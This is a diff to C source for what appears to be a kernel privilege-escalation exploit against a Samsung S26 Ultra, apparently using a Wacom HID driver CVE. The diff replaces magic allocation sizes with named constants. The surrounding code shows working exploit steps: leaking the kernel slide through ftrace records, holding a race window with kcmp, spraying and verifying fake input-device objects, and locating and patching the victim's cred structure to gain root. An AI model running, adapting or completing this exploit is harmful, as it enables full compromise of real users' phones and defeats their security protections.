@@ -2,7 +2,7 @@
  * SM-S948U (S26 Ultra, 6.12.69) S4a: in-window bprm->cred patch with the
  * CVE-2026-99491 wacom HID write.
  *
- *  - slide: raw ftrace call_site (input_allocate_device's kmalloc 1592)
+ *  - slide: raw ftrace call_site (input_allocate_device's kmalloc INPUT_DEV_REQ)
  *  - window: kcmp KCMP_VM hold (hold.c), victim frozen in exec_mmap
  *  - cred:   last kmem_cache_alloc(0xb8) by the victim at
  *            prepare_creds+0x2c
@@ -480,7 +480,7 @@ static void slide_cb(const unsigned char *p, size_t total, void *ctx)
     struct slide_ctx *c = ctx;
 
     (void)total;
-    if (u64(p, 24) == 1592 && u64(p, 32) == 2048) {
+    if (u64(p, 24) == INPUT_DEV_REQ && u64(p, 32) == INPUT_DEV_ALLOC) {
         c->site = u64(p, 8);
         c->hits++;
     }
@@ -590,7 +590,7 @@ static void cred_cb(const unsigned char *p, size_t total, void *ctx)
         return;
     if (u64(p, 8) != c->site)
         return;
-    if (u64(p, 24) != 0xb8ULL || u64(p, 32) != 0xc0ULL)
+    if (u64(p, 24) != CRED_REQ || u64(p, 32) != CRED_ALLOC)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -792,7 +792,7 @@ static int spray_verify(unsigned char *buf, unsigned long long target,
 }
 
 /* Trigger a store and prove the pad used *our* fresh fake: the input core
- * increments the fake's num_vals (0x5e0) before storing the event.  The
+ * increments the fake's num_vals (DEV_NUM) before storing the event.  The
  * message holding that buffer comes back through recv() with num_vals=1.
  * Retry with a fresh spray until the proof shows up. */
 static int store_verified(int padfd, unsigned char *buf,
@@ -896,8 +896,8 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
                 }
                 if (u64(raw, i) != site)
                     continue;
-                if (u64(raw, i + 16) != 0xb8ULL ||
-                    u64(raw, i + 24) != 0xc0ULL)
+                if (u64(raw, i + 16) != CRED_REQ ||
+                    u64(raw, i + 24) != CRED_ALLOC)
                     continue;
                 if ((u64(raw, i + 8) >> 48) != 0xffffULL)
                     continue;
@@ -917,7 +917,7 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
 
 /* signal_struct of a freshly forked child: copy_signal's
  * kmem_cache_alloc(signal_cachep) record carries the parent's pid and
- * bytes_req=sizeof(struct signal_struct)=1120.  kcmp takes the higher
+ * bytes_req=sizeof(struct signal_struct)=SIGNAL_STRUCT_SIZE.  kcmp takes the higher
  * exec_update_lock first, so the victim's signal_struct must sit above
  * the parker's; the trace lets us pick such a victim instead of betting. */
 struct sig_ctx {
@@ -933,7 +933,7 @@ static void sig_cb(const unsigned char *p, size_t total, void *ctx)
     (void)total;
     if (u32(p, 4) != (unsigned)c->pid)
         return;
-    if (u64(p, 24) != 1120ULL)
+    if (u64(p, 24) != SIGNAL_STRUCT_SIZE)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -1157,8 +1157,8 @@ static int exploit_main(int argc, char **argv)
                 if (n3 <= 0)
                     continue;
                 for (size_t i3 = 32; i3 + 32 <= (size_t)n3; i3 += 4) {
-                    if (u64(raw3, i3 + 16) == 1592ULL &&
-                        u64(raw3, i3 + 24) == 2048ULL &&
+                    if (u64(raw3, i3 + 16) == INPUT_DEV_REQ &&
+                        u64(raw3, i3 + 24) == INPUT_DEV_ALLOC &&
                         (u64(raw3, i3 + 8) >> 48) == 0xffffULL) {
                         g_ftA = u64(raw3, i3 + 8);
                         g_ftCand[g_ftN < 4 ? g_ftN : 3] = g_ftA; if (g_ftN < 4) g_ftN++; printf("[sw] input_dev cand=%#llx", g_ftA); puts("");
